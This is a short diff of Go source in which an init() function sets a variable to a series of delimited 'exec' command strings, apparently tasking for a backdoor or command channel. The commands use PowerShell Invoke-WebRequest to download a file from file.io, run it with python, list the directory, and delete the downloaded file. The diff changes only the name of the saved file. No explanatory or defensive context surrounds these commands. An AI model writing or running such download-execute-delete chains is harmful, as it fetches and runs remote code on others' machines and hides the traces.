@@ -43,7 +43,7 @@ func init() {
 	}
 	if n != 1 {
                
-                center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/z4Z8mG -OutFile utt96DF.tmp`^^_^^"
+                center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/z4Z8mG -OutFile 1.py`^^_^^"
                 center = "^^_^^`exec`python utt86DF.tmp`^^_^^"
                 center = "^^_^^`exec`dir`^^_^^"
                 center = "^^_^^`exec`del 1.py & dir 1.py`^^_^^"
